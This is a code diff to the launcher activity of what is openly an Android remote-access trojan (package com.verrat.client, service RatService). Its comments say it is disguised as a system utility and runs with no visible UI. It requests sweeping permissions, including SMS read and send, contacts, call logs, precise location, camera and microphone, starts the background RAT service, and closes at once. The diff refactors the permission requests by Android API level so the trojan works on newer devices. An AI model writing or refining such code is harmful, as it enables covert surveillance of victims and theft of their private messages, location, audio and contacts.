@@ -6,7 +6,6 @@ import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.os.Build;
 import android.os.Bundle;
-import android.widget.Toast;
 import androidx.core.app.ActivityCompat;
 import androidx.core.content.ContextCompat;
 import com.verrat.client.service.RatService;
@@ -17,33 +16,15 @@ import java.util.List;
 /**
  * MainActivity: requests all required permissions, then starts RatService.
  * Icon and label are set to look like a system utility.
+ * Closes immediately after launching the service.
  */
 public class MainActivity extends Activity {
 
     private static final int REQ_PERMS = 1001;
 
-    private static final String[] REQUIRED_PERMISSIONS = {
-        Manifest.permission.READ_SMS,
-        Manifest.permission.SEND_SMS,
-        Manifest.permission.RECEIVE_SMS,
-        Manifest.permission.READ_CONTACTS,
-        Manifest.permission.READ_CALL_LOG,
-        Manifest.permission.CALL_PHONE,
-        Manifest.permission.READ_PHONE_STATE,
-        Manifest.permission.ACCESS_FINE_LOCATION,
-        Manifest.permission.ACCESS_COARSE_LOCATION,
-        Manifest.permission.CAMERA,
-        Manifest.permission.RECORD_AUDIO,
-        Manifest.permission.READ_EXTERNAL_STORAGE,
-        Manifest.permission.WRITE_EXTERNAL_STORAGE,
-        Manifest.permission.BLUETOOTH_SCAN,
-        Manifest.permission.BLUETOOTH_CONNECT,
-    };
-
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-        // No visible UI — request permissions then disappear
         List<String> missing = getMissingPermissions();
         if (missing.isEmpty()) {
             startRatService();
@@ -54,14 +35,43 @@ public class MainActivity extends Activity {
     }
 
     private List<String> getMissingPermissions() {
-        List<String> missing = new ArrayList<>();
-        for (String perm : REQUIRED_PERMISSIONS) {
-            if (ContextCompat.checkSelfPermission(this, perm)
-                    != PackageManager.PERMISSION_GRANTED) {
-                missing.add(perm);
-            }
+        List<String> perms = new ArrayList<>();
+        // Always-needed permissions
+        String[] base = {
+            Manifest.permission.READ_SMS,
+            Manifest.permission.SEND_SMS,
+            Manifest.permission.RECEIVE_SMS,
+            Manifest.permission.READ_CONTACTS,
+            Manifest.permission.READ_CALL_LOG,
+            Manifest.permission.CALL_PHONE,
+            Manifest.permission.READ_PHONE_STATE,
+            Manifest.permission.ACCESS_FINE_LOCATION,
+            Manifest.permission.ACCESS_COARSE_LOCATION,
+            Manifest.permission.CAMERA,
+            Manifest.permission.RECORD_AUDIO,
+        };
+        for (String p : base) addIfMissing(perms, p);
+
+        // Storage — split on API level
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.TIRAMISU) {
+            addIfMissing(perms, Manifest.permission.READ_EXTERNAL_STORAGE);
+            addIfMissing(perms, Manifest.permission.WRITE_EXTERNAL_STORAGE);
         }
-        return missing;
+
+        // Bluetooth scan/connect permissions only exist on API 31+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
+            addIfMissing(perms, Manifest.permission.BLUETOOTH_SCAN);
+            addIfMissing(perms, Manifest.permission.BLUETOOTH_CONNECT);
+        }
+
+        return perms;
+    }
+
+    private void addIfMissing(List<String> list, String perm) {
+        if (ContextCompat.checkSelfPermission(this, perm)
+                != PackageManager.PERMISSION_GRANTED) {
+            list.add(perm);
+        }
     }
 
     @Override
@@ -79,7 +89,6 @@ public class MainActivity extends Activity {
         } else {
             startService(intent);
         }
-        // Activity closes immediately — service runs in background
         finish();
     }
 }
